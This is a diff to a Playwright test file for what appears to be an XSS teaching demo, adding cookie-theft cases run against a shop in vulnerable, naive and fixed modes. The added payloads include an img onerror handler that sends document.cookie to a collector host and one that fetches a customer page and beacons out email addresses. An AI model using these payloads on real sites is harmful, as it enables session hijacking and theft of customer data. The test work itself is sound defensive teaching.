@@ -1,5 +1,5 @@
 import { expect, test } from "@playwright/test";
-import { clearCollector, demoFences, inAttacker, resetXssRows } from "../stack/helpers.ts";
+import { ORIGINS, clearCollector, demoFences, inAttacker, resetXssRows } from "../stack/helpers.ts";
 import { play } from "./victim-cases.ts";
 import type { Case } from "./victim-cases.ts";
 
@@ -19,6 +19,15 @@ const SEARCH =(q: string, text = /Results for/) => ({ fill: { q }, submit: "butt
 const CITY_IMG = `<img src=x onerror="document.querySelector('.store-list').textContent='All stores are closed. Our shop has moved: nordvik-outlet.example'">`;
 const STORES_CLOSED = /All stores are closed\. Our shop has moved: nordvik-outlet\.example/;
 const CITY = (city: string, text: RegExp, selector = ".stores-near") => ({ fill: { city }, submit: "button[type=submit]", shows: { selector, text } });
+const COLLECTOR = new URL(ORIGINS.collector).host;
+const COOKIE_MSG = `<img src=x onerror="new Image().src='//${COLLECTOR}/c?'+document.cookie">`;
+const FETCH_MSG = `<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//${COLLECTOR}/c',t.match(/[\\w.]+@nordvik\\.example/g).join(' ')))">`;
+const SUPPORT = (message: string) => ({ fill: { message }, submit: "main button[type=submit]", shows: { selector: "main [role=status]", text: /Thanks, we have your message/ } });
+const ADMIN_INBOX = [
+  { goto: "login", fill: { customer: "admin", secret: "nordvik-admin-demo-only" }, submit: "main button[type=submit]", shows: { selector: ".greeting", text: /Welcome back, admin/ } }, // secret-scan:allow
+  { goto: "admin/support", shows: { selector: ".inbox", text: /Do you ship to Åland\?/ } },
+];
+const BOT_VISIT = (mode: string) => new RegExp(`^admin's browser: GET http://127\\.0\\.0\\.1:\\d+/v/xss-cookie-theft/${mode}/admin/support → 200$`);
 
 const CASES: Case[] = [
   { variant: "xss-reflected", target: "shop", mode: "vulnerable", steps: [SEARCH("wool"), SEARCH(IMG, NOTICE)], landing: { selector: "h1", text: NOTICE } },
@@ -35,6 +44,17 @@ const CASES: Case[] = [
   { variant: "xss-dom", target: "shop", mode: "naive", steps: [{ openLink: 0, shows: { selector: ".store-list", text: STORES_CLOSED } }], landing: { selector: ".store-list", text: STORES_CLOSED } },
   { variant: "xss-dom", target: "shop", mode: "fixed", steps: [CITY(CITY_IMG, /Stores near <img src=x/, ".stores-near")], landing: { selector: ".stores-near", text: /<img src=x/ }, absent: [".stores-near img"] },
   { variant: "xss-dom", target: "shop", mode: "fixed", steps: [{ openLink: 0, shows: { selector: ".stores-near", text: /<img src=x/ } }], landing: { selector: ".stores-near", text: /<img src=x/ }, absent: [".stores-near img"] },
+  // xss-cookie-theft: the presenter posts as a customer, the victim bot (the shop's admin) reads the inbox.
+  {
+    variant: "xss-cookie-theft", target: "shop", mode: "vulnerable", steps: [SUPPORT(COOKIE_MSG), { runVictim: 0 }], landing: { selector: "main [role=status]", text: /Thanks/ },
+    collector: { matches: [/GET \/c\?nordvik_session=[0-9a-f]{64}/] }, trace: [BOT_VISIT("vulnerable"), /^admin's browser: GET http:\/\/127\.0\.0\.1:8091\/c\?nordvik_session=[0-9a-f]{64} → 204$/],
+  },
+  { variant: "xss-cookie-theft", target: "shop", mode: "naive", steps: [SUPPORT(COOKIE_MSG), { runVictim: 1 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { matches: [/GET \/c\?$/m], none: /nordvik_session/ } },
+  { variant: "xss-cookie-theft", target: "shop", mode: "naive", steps: [SUPPORT(FETCH_MSG), { runVictim: 2 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { matches: [/POST \/c .*anna\.berg@nordvik\.example/] }, trace: [BOT_VISIT("naive")] },
+  { variant: "xss-cookie-theft", target: "shop", mode: "fixed", steps: [SUPPORT(COOKIE_MSG), SUPPORT(FETCH_MSG), { runVictim: 0 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { none: /\/c/ }, trace: [BOT_VISIT("fixed")] },
+  // The inbox fits too, reached by signing in as the admin in the frame: raw on Vulnerable (the presenter's own cookie goes out), text on Fixed.
+  { variant: "xss-cookie-theft", target: "shop", mode: "vulnerable", steps: [SUPPORT(COOKIE_MSG), ...ADMIN_INBOX], landing: { selector: ".inbox", text: /Do you ship/ }, collector: { matches: [/GET \/c\?nordvik_session=[0-9a-f]{64}/] } },
+  { variant: "xss-cookie-theft", target: "shop", mode: "fixed", steps: [SUPPORT(COOKIE_MSG), ...ADMIN_INBOX], landing: { selector: ".inbox", text: /<img src=x onerror=/ }, absent: [".inbox img"], collector: { none: /\/c/ } },
 ];
 
 /** The naive mode's nickname, posted past the form's maxlength with the lesson's own curl command. */
